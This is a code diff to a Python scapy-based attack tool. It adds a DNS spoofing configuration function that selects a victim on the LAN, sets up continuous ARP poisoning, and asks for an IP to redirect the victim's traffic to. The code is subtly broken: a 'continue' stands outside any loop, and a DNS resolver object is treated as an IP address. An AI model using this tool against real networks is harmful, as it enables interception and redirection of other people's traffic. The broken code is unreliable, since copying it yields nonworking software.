@@ -1,4 +1,6 @@
+from io import UnsupportedOperation
 import logging
+import dns.resolver
 from scapy.all import *
 import re
 import sys
@@ -174,3 +176,109 @@ def get_apr_poisoning_config(devices):
         "num_rounds": num_rounds,
         "transmission_delay": transmission_delay,
     }
+
+
+# Note, for now it supports only single target DNS spoofing
+def get_dns_spoofing_config(devices) -> dict:
+    logger = logging.getLogger(__name__)
+
+    while True:
+        target_num_input: str = input("Which device to target?\n> ")
+        try:
+            target_num: int = int(target_num_input)
+        # TODO: Use the actual Exception that int would throw
+        except Exception:
+            print("Invalid targets.")
+            logger.exception(f"User provided invalid target: {target_num_input}")
+            continue
+
+        if not 0 <= target_num <= (len(devices) - 1):
+            print("Device does not exist")
+            logger.warning("User specified a device that does not exist")
+            continue
+
+        logger.info(f"User chose target: {target_num}.")
+        break
+
+    # Get the MAC of the target
+    victim_MAC: str = ""
+    if 0 <= target_num <= len(devices) - 1:
+        victim_MAC = devices[target_num]["MAC"] 
+
+    # Get the IP address that the user wants to impersonate
+    # It is important to determine if DNS server is in LAN. If it isnt then i need to
+    # impersonate the gateway and forward trafic to it (become a proxy).
+    who_i_pretend_to_be_IP = dns.resolver.Resolver()
+    if not is_valid_ip(who_i_pretend_to_be_IP):
+        print("Invalid IP.")
+        logger.warning(
+            f"User provided invalid IP for who_i_pretend_to_be_IP: {who_i_pretend_to_be_IP}"
+        )
+        continue
+    # TODO: support DNS server out of LAN
+    if not is_private_IP(who_i_pretend_to_be_IP):
+        print("DNS server out of LAN")
+        logger.warning("DNS server out of LAN: NOT YET SUPPORTED")
+        raise UnsupportedOperation("DNS Server out of LAN not supported")
+
+    # Get the delay between rounds
+    while True:
+        try:
+            transmission_delay = int(
+                input("""
+                    Transmission delay between rounds for the ARP poisoning part of the attack
+                    \tseconds; int value
+                    > 
+                    """)
+            )
+        except Exception as e:
+            print("Invalid delay.")
+            logger.exception("User provided invalid transmission delay")
+            continue
+        if transmission_delay <= 0:
+            print("Invalid delay.")
+            logger.warning(
+                f"User provided invalid transmission delay: {transmission_delay}"
+            )
+            continue
+        break
+
+    # Get the number of transmission rounds
+    # Here it must be -1 because it needs to poison as long as the spoofing goes
+    num_rounds = -1
+
+    # Use the MAC of the interface scapy will actually transmit on not the
+    # host's hardware MAC (getnode() from sockets returns an int for the wrong interface)
+    my_MAC = get_if_hwaddr(conf.iface)
+
+    victim_IP: str = devices[target_num]["IP"]
+
+    while True:
+        ip_to_redirect_to: str = input("To which IP to redirect the victim?\n\tno mask.\n> ")
+        if not is_valid_ip(ip_to_redirect_to):
+            print("Invalid IP.")
+            logger.warning(
+                    f"User provided invalid IP for ip_to_redirect_to: {ip_to_redirect_to}"
+                    )
+            continue
+        break
+
+    return {
+        "arp_conf": {
+            "victim_MAC": victim_MAC,
+            "who_i_pretend_to_be_IP": who_i_pretend_to_be_IP,
+            "my_MAC": my_MAC,
+            "num_rounds": num_rounds,
+            "transmission_delay": transmission_delay,
+        },
+        "victim_IP": victim_IP,
+        # This will be used later when i implement out-of-LAN DNS server
+        "is_DNS_in_LAN": True,
+        "ip_to_redirect_to": ip_to_redirect_to
+    }
+
+
+def is_private_IP(ip: str) -> bool:
+    a, b, _, _ = map(int, ip.split("."))
+
+    return a == 10 or (a == 172 and 16 <= b <= 31) or (a == 192 and b == 168)
